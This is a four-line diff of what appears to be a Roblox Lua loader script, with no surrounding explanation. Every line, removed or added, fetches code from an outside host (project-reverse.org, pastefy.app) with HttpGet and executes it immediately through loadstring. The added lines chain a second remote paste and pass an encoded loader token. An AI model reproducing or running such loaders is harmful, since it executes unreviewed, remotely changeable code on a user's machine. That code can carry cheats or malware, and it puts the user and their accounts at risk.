@@ -1,1 +1,4 @@
-loadstring(game:HttpGet("https://project-reverse.org/api/run/e4eb77b7f292457e9d823ce4d30f2f64"))()
+ID="4c78314a-bc55-43c0-9947-1c9db37afdab"
+RUN_AFTER=loadstring(game:HttpGet("https://pastefy.app/LJ7Xjzzf/raw"))()
+
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjRjNzgzMTRhLWJjNTUtNDNjMC05OTQ3LTFjOWRiMzdhZmRhYiIsImtpbmQiOiJsb2FkZXIifQ"))()
